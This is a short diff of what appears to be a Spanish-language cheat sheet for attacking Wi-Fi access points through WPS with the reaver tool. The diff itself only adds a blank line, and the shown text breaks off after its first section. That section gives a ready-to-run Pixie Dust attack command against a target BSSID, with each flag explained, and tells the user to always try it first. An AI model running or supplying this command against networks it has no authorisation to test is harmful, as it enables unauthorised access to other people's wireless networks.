@@ -1,6 +1,7 @@
 # reaver — Ataque WPS PIN + Pixie Dust
 
 ## Pixie Dust (intentar SIEMPRE primero)
+
 ```bash
 reaver -i wlan0mon -b [BSSID] -vv -K 1 -N
 # -K 1 = Pixie Dust | -N = no NACK | -vv = verbose maximo
